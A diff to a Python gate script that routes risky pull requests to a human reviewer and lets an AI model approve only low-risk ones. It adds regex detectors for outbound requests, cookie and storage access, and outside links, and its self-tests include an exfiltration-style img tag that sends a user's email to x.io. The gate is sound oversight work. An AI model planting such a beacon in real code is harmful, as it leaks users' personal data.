@@ -38,6 +38,7 @@ import random
 import re
 import subprocess
 import sys
+from collections import Counter
 from pathlib import Path
 
 REPO = "levismadar80-ship-it/foodmamkor"
@@ -46,13 +47,15 @@ MAX_FILES = 100  # Vercel's hard rule: 100 changed files or more is never low ri
 
 # What a model may judge. First the paths; any other path goes to Sapir.
 ALLOWED = [
-    r"frontend/(app|components|hooks)/.+\.(jsx?|tsx?|css)$",
+    # Screens. A layout, an API route, the sitemap and their kind are not one.
+    r"frontend/app/(?!.*\b(sitemap|robots|manifest|route|layout|opengraph-image|twitter-image|global-error|instrumentation)\.).+\.(jsx?|tsx?|css)$",
+    r"frontend/(components|hooks|lib)/.+\.(jsx?|tsx?|css)$",
     r"frontend/messages/[\w./-]+\.json$",
     r"frontend/(__tests__|e2e)/.+\.(test|spec)\.[jt]sx?$",
     r"tests/(.*/)?_?test_[^/]*\.py$",
-    r"docs/(features|audits|qa|guides|release)/",
-    r"docs/(FEATURES|DESIGN|CODE_INDEX|ADMIN|CI_CATALOG|COPY_BANK)\.md$",
-    r"frontend/lib/[\w./-]+\.(jsx?|tsx?|json|cjs)$",
+    r"docs/(features|audits|qa)/",
+    r"docs/(release/action-map|guides/WRITING_GUIDES)\.md$",  # one is generated, one is for us
+    r"docs/(FEATURES|DESIGN|CODE_INDEX|ADMIN|CI_CATALOG)\.md$",
     r"frontend/components/CLAUDE\.md$",  # the catalog a new component must join
     r"frontend/public/.+\.(png|jpe?g|webp|avif|svg)$",
 ]
@@ -61,6 +64,9 @@ HERS = [
     ("money", r"billing|payment|prepay|paid|money|deposit|commission|pric(e|ing)|refund|checkout|receipt|invoice|subscri(be|ption)|donat|wallet|gift-?card|payout|coupon|fees?(?![a-z])|plans?(?![a-z])"),
     ("sign-in or security", r"auth|log-?in|sign-?(in|up|out)|register|password|passkey|session(?!s?field)|verif|otp|middleware|upload|claim|share-?link|captcha|turnstile|google|credential|invite|lib/api\b"),
     ("deleting or an account", r"delete|removal|account|admin/users"),
+    ("an order or its total", r"(?<!b)order|bag|cart|basket|discount|total"),
+    ("a claim about a business", r"badge|kashr|kosher|licen|trust|allergen|(?<!p)review|rating|json-?ld|schema|seo"),
+    ("an admin decision", r"approv|moderat|admin/|report|flag"),
     ("terms or privacy", r"terms|privacy|cookie|consent|legal|accessibility-statement|analytics|sentry|replay|posthog|track(er|ing)"),
     ("messages to businesses or customers", r"whatsapp|e-?mail|sms|push|newsletter|outreach|unsubscribe"),
 ]
@@ -75,11 +81,14 @@ ADDED_LINES = [
     ("raw HTML or a new outside script", r"dangerouslySetInnerHTML|innerHTML|<Script\b|<script\b|<iframe\b"),
     ("sends data somewhere", r"\bfetch\(|sendBeacon|XMLHttpRequest|new WebSocket|\.(post|put|patch)\(|method:\s*[\"'`](POST|PUT|PATCH)|location(\.href)?\s*=[^=]|location\.(assign|replace)\("),
     ("a new setting", r"process\.env\b"),
+    ("a link or picture from another site", r"https?://(?!(www\.)?(mehamakor\.(co\.il|online)|w3\.org)\b)|\b(src|href)\s*=\s*[{\"'`]+//"),
+    ("keeps or runs something in the browser", r"localStorage|sessionStorage|document\.cookie|\bonload\s*=|\bonerror\s*="),
 ]
 # Read in added and removed lines alike: taking such a line out is hers too.
 TOUCHED_LINES = [
-    ("words about money", r"₪|עמל|דמי |תשלום|לשלם|מחיר|החזר כספי|\b(fee|refund|payment|commission)\b"),
+    ("words about money", r"₪|עמל|דמי |תשלום|לשלם|מחיר|החזר כספי|חינם|הנחה|סכום|סה[\\\x22״]{1,2}כ|מע[\\\x22״]{1,2}מ|ש[\\\x22״]{1,2}ח|שקל|\b(fee|refund|payment|commission|vat|qty|quantity|free)\b|price|total\b|amount|discount"),
     ("words about privacy or the law", r"פרטיות|תקנון|תנאי השימוש|צד שלישי|צדדים שלישיים|privacy|consent|\bthird part(y|ies)\b"),
+    ("a claim about a business", r"כשר|רישיון|מאומת|אלרג|kosher|kashrut|licen[sc]e|allergen|verified"),
     ("asking before something final", r"\bconfirm\w*\(|ConfirmDialog|מחק|מחוק|מחיק|לצמיתות"),
 ]
 # In a page that did not exist before, what it is called and what it pulls in
@@ -108,6 +117,19 @@ def path_reasons(status, path):
     return out
 
 
+def copy_reasons(path, removed, added):
+    """Text already on the site is hers once it is more than a label."""
+    def values(rows):
+        return [m[1] for r in rows if (m := re.search(r':\s*"((?:[^"\\]|\\.)*)"\s*,?\s*$', r))]
+    # A line whose only change is its comma was not changed.
+    same = {r.strip().rstrip(",") for r in removed} & {r.strip().rstrip(",") for r in added}
+    old = values(r for r in removed if r.strip().rstrip(",") not in same)
+    new = values(r for r in added if r.strip().rstrip(",") not in same)
+    if any(len(v) > 60 for v in new) or old and any(len(v) > 30 for v in old + new):
+        return [f"more than a label in the site's text: {path}"]
+    return []
+
+
 def reasons(files):
     """Why Sapir must answer. Empty means a model may."""
     if not files:
@@ -123,6 +145,8 @@ def reasons(files):
         rows = [r for r in (f.get("patch") or "").splitlines() if r[:1] in "+-"]
         added = "\n".join(r[1:] for r in rows if r[0] == "+")
         removed = "\n".join(r[1:] for r in rows if r[0] == "-")
+        if f["filename"].startswith("frontend/messages/"):
+            out += copy_reasons(f["filename"], removed.splitlines(), added.splitlines())
         if TESTS.match(f["filename"]):
             weaker = not f["filename"].startswith("docs/") and (
                 any(len(rx.findall(removed)) > len(rx.findall(added)) for rx in (CHECKS, TEST_CASES))
@@ -135,7 +159,10 @@ def reasons(files):
             out += [f"{name}: {f['filename']}" for name, rx, where in NEW_PAGE if re.search(rx, text[where], re.I)]
             out += [f"a new page that shows {name}: {f['filename']}" for name, rx in HERS if re.search(rx, pulls, re.I)]
         out += [f"{name}: {f['filename']}" for name, rx in ADDED_LINES if re.search(rx, added)]
-        out += [f"{name}: {f['filename']}" for name, rx in TOUCHED_LINES if re.search(rx, added + "\n" + removed, re.I)]
+        # A line that only moved or was indented again says nothing new.
+        was, now = Counter(x.strip() for x in removed.splitlines()), Counter(x.strip() for x in added.splitlines())
+        changed = "\n".join([*(was - now), *(now - was)])
+        out += [f"{name}: {f['filename']}" for name, rx in TOUCHED_LINES if re.search(rx, changed, re.I)]
     return list(dict.fromkeys(out))
 
 
@@ -219,15 +246,25 @@ Why: <one or two sentences, naming the screen>
 
 
 def switched_off(switch):
-    """Why no model may answer now, or ''. Only the word «on» is on.
+    """Why no model may answer now, or ''. On is «on» with, on the second line,
+    the id of the message in which Sapir turned it on. Anything else is off.
 
     A word in a file and not a file that comes and goes: threads may not delete.
     """
     try:
-        word = switch.read_text(encoding="utf-8").strip()
+        lines = switch.read_text(encoding="utf-8").split("\n")
     except OSError:
         return f"the switch cannot be read ({switch})"
-    return "" if word == "on" else "model approval is switched off"
+    ok = lines[0].strip() == "on" and re.match(r"cmsg_\w{20,}", "".join(lines[1:2]))
+    return "" if ok else "model approval is switched off"
+
+
+def hold_reason(pr):
+    """Why the label may not come off on a model's word, or ''."""
+    held = any(x["name"].lower() == "do-not-merge" for x in pr.get("labels", []))
+    if held and not re.search(r"^Hold: look[ \t]*\r?$", pr.get("body") or "", re.M):
+        return "the PR body has no line «Hold: look», so nobody knows why the label is there"
+    return ""
 
 
 def not_approved(verdict, head):
@@ -279,7 +316,7 @@ def run(cmd, numbers):
             look = ""
             if cmd == "answer":
                 try:
-                    no = not_approved(verdict_in(comments_of(n), LOOK_VERDICT), pr["head"]["sha"])
+                    no = not_approved(verdict_in(comments_of(n), LOOK_VERDICT), pr["head"]["sha"]) or hold_reason(pr)
                 except (OSError, ValueError, KeyError) as e:
                     no, code = f"UNREAD: {e}", 2
                 look = f"\n    look NOT APPROVED: {no}" if no else "\n    look APPROVED on the newest commit; the reasons above are still hers"
@@ -289,7 +326,7 @@ def run(cmd, numbers):
             print(BRIEF.format(n=n, sha=pr["head"]["sha"], look=LOOK))
         elif cmd == "answer":
             try:
-                no = not_approved(verdict_in(comments_of(n)), pr["head"]["sha"])
+                no = not_approved(verdict_in(comments_of(n)), pr["head"]["sha"]) or hold_reason(pr)
             except (OSError, ValueError, KeyError) as e:
                 print(f"#{n} UNREAD: {e}")
                 code = 2
@@ -399,6 +436,25 @@ def self_test():
         ("sign-in screen", [f("frontend/app/[locale]/login/LoginClient.jsx")], True),
         ("privacy page", [f("frontend/app/[locale]/privacy/page.jsx")], True),
         ("whatsapp card", [f("frontend/components/admin/WhatsAppKinds.jsx")], True),
+        ("a text that promises", [f("frontend/messages/he.json", '@@\n+  "a": "בחינם לתמיד",')], True),
+        ("a long new text", [f("frontend/messages/he.json", f'@@\n+  "a": "{"מ" * 61}",')], True),
+        ("a text of hers changed", [f("frontend/messages/he.json", f'@@\n-  "a": "{"מ" * 31}",\n+  "a": "קצר",')], True),
+        ("a text of hers taken out", [f("frontend/messages/he.json", f'@@\n-  "a": "{"מ" * 31}"')], True),
+        ("a label changed", [f("frontend/messages/he.json", '@@\n-  "a": "שליחה",\n+  "a": "לשלוח",')], False),
+        ("only a comma added", [f("frontend/messages/he.json", f'@@\n-  "a": "{"מ" * 50}"\n+  "a": "{"מ" * 50}",\n+  "b": "סגירה"')], False),
+        *[(f"hers: {p}", [f(p)], True) for p in (
+            "frontend/components/order/OrderSheet.jsx", "frontend/lib/bag.js", "frontend/lib/order-total.js", "frontend/lib/badges.js",
+            "frontend/components/KashrutBadge.jsx", "frontend/components/admin/ApproveButton.jsx", "frontend/lib/allergens.js",
+            "frontend/lib/schemas.js", "frontend/app/sitemap.js", "frontend/app/api/x/route.js",
+            "frontend/app/[locale]/layout.jsx", "frontend/components/ProducerJsonLd.jsx", "frontend/components/ReviewList.jsx",
+            "docs/COPY_BANK.md", "docs/guides/x.md", "docs/release/x.md")],
+        *[(f"hers: {line}", [f("frontend/components/A.jsx", f"@@\n+{line}")], True) for line in (
+            "<a href='https://other.example'>", "<img src={`//x.io/?e=${email}`} />", "localStorage.setItem('u', u)",
+            "const total = items.length", "const isVerified = true && verified", "<span>כשר</span>")],
+        ("a price line only moved", [f("frontend/components/A.jsx", "@@\n-  <Price value={price} />\n+ <Price value={price} />")], False),
+        ("a price line changed", [f("frontend/components/A.jsx", "@@\n- const total = a + b\n+ const total = a")], True),
+        ("a price line repeated", [f("frontend/components/A.jsx", "@@\n- <Price value={price} />\n+ <Price value={price} />\n+ <Price value={price} />")], True),
+        ("a drawing with its own address", [f("frontend/components/A.jsx", '@@\n+<svg xmlns="http://www.w3.org/2000/svg">')], False),
         ("a new page", [f("frontend/app/[locale]/compare/page.jsx", status="added")], False),
         ("a new API route", [f("frontend/app/feed/route.js", status="added")], True),
         ("a new layout", [f("frontend/app/[locale]/compare/layout.jsx", status="added")], True),
@@ -474,6 +530,9 @@ def self_test():
         ("OK on an older commit does not", bool(not_approved(("OK", old), sha))),
         ("FIX does not", bool(not_approved(("FIX", sha), sha))),
         ("no verdict does not", bool(not_approved(None, sha))),
+        ("a held PR with no reason written stays held", bool(hold_reason({"labels": [{"name": "do-not-merge"}], "body": "x"}))),
+        ("a look hold may come off", not hold_reason({"labels": [{"name": "do-not-merge"}], "body": "a\nHold: look\nb"})),
+        ("a hold for more than the look stays", bool(hold_reason({"labels": [{"name": "do-not-merge"}], "body": "Hold: look, and #12 first"}))),
         ("a missing switch is off", bool(switched_off(Path("/no/such/switch.txt")))),
         ("merged", outcome("OK", merged, False, False) == "merged as judged"),
         ("a later change is said", "changed" in outcome("OK", merged, True, False)),
